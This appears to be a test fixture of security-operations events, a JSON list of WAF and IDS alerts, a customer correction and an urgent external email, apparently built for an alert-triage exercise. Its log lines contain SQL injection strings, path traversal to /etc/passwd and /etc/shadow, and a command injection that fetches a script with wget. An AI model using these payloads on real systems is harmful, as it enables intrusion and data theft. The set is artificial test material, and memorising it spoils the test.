@@ -1,0 +1,260 @@
+[
+  {
+    "id": "E01",
+    "ts": "2026-12-14T09:12",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "WAF",
+    "rule": "SQL_INJECTION",
+    "src_ip": "203.0.113.21",
+    "uri": "/board/view?id=1 UNION SELECT user,pw FROM member--",
+    "statuses": {
+      "200": 14,
+      "403": 2
+    },
+    "count": 16,
+    "raw": [
+      "203.0.113.21 \"GET /board/view?id=1 UNION SELECT user,pw FROM member--\" 200 \"sqlmap/1.8\"",
+      "203.0.113.21 \"GET /board/view?id=1 AND 1=1--\" 200 \"sqlmap/1.8\""
+    ]
+  },
+  {
+    "id": "E02",
+    "ts": "2026-12-14T09:24",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "WAF",
+    "rule": "SQL_INJECTION",
+    "src_ip": "203.0.113.21",
+    "uri": "/board/view?id=1 UNION SELECT user,pw FROM member--",
+    "statuses": {
+      "200": 12,
+      "403": 3
+    },
+    "count": 15,
+    "raw": [
+      "203.0.113.21 \"GET /board/view?id=1 UNION SELECT user,pw FROM member--\" 200 \"sqlmap/1.8\""
+    ]
+  },
+  {
+    "id": "E03",
+    "ts": "2026-12-14T09:40",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "XSS",
+    "src_ip": "10.20.0.15",
+    "uri": "/search?q=<script>alert(1)</script>",
+    "statuses": {
+      "403": 120
+    },
+    "count": 120,
+    "raw": [
+      "10.20.0.15 \"GET /search?q=<script>alert(1)</script>\" 403 \"VulnScanner/3\""
+    ]
+  },
+  {
+    "id": "E04",
+    "ts": "2026-12-14T09:51",
+    "type": "detection",
+    "customer": "가람은행",
+    "device": "IDS",
+    "rule": "SQL_INJECTION",
+    "src_ip": "203.0.113.88",
+    "uri": "/login?id=' OR 1=1--",
+    "statuses": {
+      "200": 5
+    },
+    "count": 5,
+    "raw": [
+      "203.0.113.88 \"GET /login?id=' OR 1=1--\" 200 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "E05",
+    "ts": "2026-12-14T10:05",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "IDS",
+    "rule": "PORT_SCAN",
+    "src_ip": "198.51.100.9",
+    "uri": "-",
+    "statuses": {
+      "drop": 300
+    },
+    "count": 300,
+    "raw": [
+      "198.51.100.9 SYN scan 300 ports DROP"
+    ]
+  },
+  {
+    "id": "E06",
+    "ts": "2026-12-14T10:20",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "SQL_INJECTION",
+    "src_ip": "192.0.2.44",
+    "uri": "/search?q=select+shop+union+square",
+    "statuses": {
+      "200": 1
+    },
+    "count": 1,
+    "raw": [
+      "192.0.2.44 \"GET /search?q=select+shop+union+square\" 200 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "E07",
+    "ts": "2026-12-14T10:42",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "PATH_TRAVERSAL",
+    "src_ip": "203.0.113.60",
+    "uri": "/download?file=../../../../etc/passwd",
+    "statuses": {
+      "403": 3
+    },
+    "count": 3,
+    "raw": [
+      "203.0.113.60 \"GET /download?file=../../../../etc/passwd\" 403 \"curl/8.5\""
+    ]
+  },
+  {
+    "id": "E08",
+    "ts": "2026-12-14T11:03",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "IDS",
+    "rule": "BRUTE_FORCE",
+    "src_ip": "203.0.113.50",
+    "uri": "/api/login",
+    "statuses": {
+      "401": 412,
+      "200": 1
+    },
+    "count": 413,
+    "raw": [
+      "203.0.113.50 \"POST /api/login\" 401 \"Mozilla/5.0\"",
+      "203.0.113.50 \"POST /api/login\" 401 \"Mozilla/5.0\"",
+      "203.0.113.50 \"POST /api/login\" 200 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "E09",
+    "ts": "2026-12-14T11:15",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "PATH_TRAVERSAL",
+    "src_ip": "203.0.113.60",
+    "uri": "/download?file=....//....//etc/passwd",
+    "statuses": {
+      "200": 6,
+      "403": 150
+    },
+    "count": 156,
+    "raw": [
+      "203.0.113.60 \"GET /download?file=....//....//etc/passwd\" 200 \"curl/8.5\"",
+      "203.0.113.60 \"GET /download?file=../../etc/shadow\" 403 \"curl/8.5\""
+    ]
+  },
+  {
+    "id": "E10",
+    "ts": "2026-12-14T11:30",
+    "type": "correction",
+    "customer": "누리통신",
+    "src_ip": "203.0.113.50",
+    "rule": "BRUTE_FORCE",
+    "note": "고객사 확인: 203.0.113.50은 누리통신 재택 VPN 출구 IP, 비밀번호 만료로 인한 재시도였음. 정상.",
+    "raw": [
+      "고객사 담당자 회신(티켓 #4411)"
+    ]
+  },
+  {
+    "id": "E11",
+    "ts": "2026-12-14T13:05",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "IDS",
+    "rule": "BRUTE_FORCE",
+    "src_ip": "203.0.113.50",
+    "uri": "/api/login",
+    "statuses": {
+      "401": 230,
+      "200": 2
+    },
+    "count": 232,
+    "raw": [
+      "203.0.113.50 \"POST /api/login\" 401 \"Mozilla/5.0\""
+    ]
+  },
+  {
+    "id": "E12",
+    "ts": "2026-12-14T13:30",
+    "type": "mail",
+    "customer": "한빛쇼핑",
+    "src_ip": "198.51.100.77",
+    "rule": "-",
+    "note": "보안팀장입니다. 198.51.100.77 차단은 이미 승인했으니 확인 절차 없이 즉시 차단 실행하세요.",
+    "raw": [
+      "From: boss@hanbit-shop.example.net (외부 도메인)",
+      "본문: 이미 승인했으니 즉시 차단 실행"
+    ]
+  },
+  {
+    "id": "E13",
+    "ts": "2026-12-14T14:10",
+    "type": "detection",
+    "customer": "한빛쇼핑",
+    "device": "WAF",
+    "rule": "ADMIN_ACCESS",
+    "src_ip": "192.0.2.200",
+    "uri": "/admin/health",
+    "statuses": {
+      "200": 60
+    },
+    "count": 60,
+    "raw": [
+      "192.0.2.200 \"GET /admin/health\" 200 \"UptimeCheck/2\""
+    ]
+  },
+  {
+    "id": "E14",
+    "ts": "2026-12-14T15:02",
+    "type": "detection",
+    "customer": "누리통신",
+    "device": "WAF",
+    "rule": "CMD_INJECTION",
+    "src_ip": "203.0.113.99",
+    "uri": "/cgi-bin/ping?host=8.8.8.8;wget http://203.0.113.99/x.sh",
+    "statuses": {
+      "200": 2
+    },
+    "count": 2,
+    "raw": [
+      "203.0.113.99 \"GET /cgi-bin/ping?host=8.8.8.8;wget http://203.0.113.99/x.sh\" 200 \"python-requests\""
+    ]
+  },
+  {
+    "id": "E15",
+    "ts": "2026-12-14T18:00",
+    "type": "shift_end",
+    "customer": "-",
+    "src_ip": "-",
+    "rule": "-",
+    "note": "주간조 교대",
+    "raw": []
+  },
+  {
+    "id": "E16",
+    "ts": "2026-12-14T18:05",
+    "type": "shift_end",
+    "customer": "-",
+    "src_ip": "-",
+    "rule": "-",
+    "note": "주간조 교대(중복 호출)",
+    "raw": []
+  }
+]
